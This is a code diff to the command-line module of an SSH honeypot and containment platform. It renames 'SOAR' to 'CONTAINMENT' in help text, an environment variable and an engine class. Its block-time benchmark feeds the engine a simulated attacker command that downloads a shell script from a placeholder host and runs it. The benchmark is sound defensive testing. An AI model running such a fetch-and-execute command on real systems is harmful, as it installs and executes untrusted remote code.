@@ -34,7 +34,7 @@ except ImportError:
 if _HAS_CLI:
     app = typer.Typer(
         name="cloudsentinel",
-        help="CloudSentinel Event-Driven Honeypot & SOAR Platform",
+        help="CloudSentinel Event-Driven Honeypot & CONTAINMENT Platform",
         add_completion=False,
     )
     console = Console()
@@ -48,7 +48,7 @@ PACKAGE_ROOT = Path(__file__).resolve().parent
 def _header():
     if console:
         console.print(Panel.fit(
-            "[bold blue]CloudSentinel[/] [dim]v2.1[/]: Event-Driven SSH Honeypot & SOAR",
+            "[bold blue]CloudSentinel[/] [dim]v2.1[/]: Event-Driven SSH Honeypot & CONTAINMENT",
             border_style="blue",
         ))
 
@@ -91,7 +91,7 @@ if _HAS_CLI:
 
         with console.status("[green]Starting CloudSentinel...", spinner="dots"):
             console.print(f"[dim]Config:[/] {config}")
-            console.print(f"[dim]Profile:[/] [bold]{os.getenv('SOAR_ACTIVE_PROFILE', 'local')}[/]")
+            console.print(f"[dim]Profile:[/] [bold]{os.getenv('CONTAINMENT_ACTIVE_PROFILE', 'local')}[/]")
         asyncio.run(_run())
 
 
@@ -102,7 +102,7 @@ if _HAS_CLI:
             int, typer.Option("--iterations", "-n", help="Number of test iterations")
         ] = 10,
         redis_url: Annotated[
-            str, typer.Option("--redis-url", help="Redis URL for SOAR state")
+            str, typer.Option("--redis-url", help="Redis URL for CONTAINMENT state")
         ] = "redis://localhost:6379/0",
     ):
         """Run MTTB (Mean Time to Block) benchmark."""
@@ -112,9 +112,9 @@ if _HAS_CLI:
         async def _bench():
             import time
 
-            from .soar import SOAREngine
+            from .containment import CONTAINMENTEngine
 
-            soar = SOAREngine(
+            containment = CONTAINMENTEngine(
                 risk_threshold=30,
                 firewall_dry_run=True,
                 mttb_target_ms=100,
@@ -130,7 +130,7 @@ if _HAS_CLI:
 
                 for i in range(iterations):
                     t0 = time.perf_counter()
-                    await soar.process_event(f"bench_{i}", {
+                    await containment.process_event(f"bench_{i}", {
                         "eventid": "cloudsentinel.command.input",
                         "input": "wget http://evil.example/bot.sh && bash -c ./bot.sh",
                         "src_ip": "8.8.8.8",
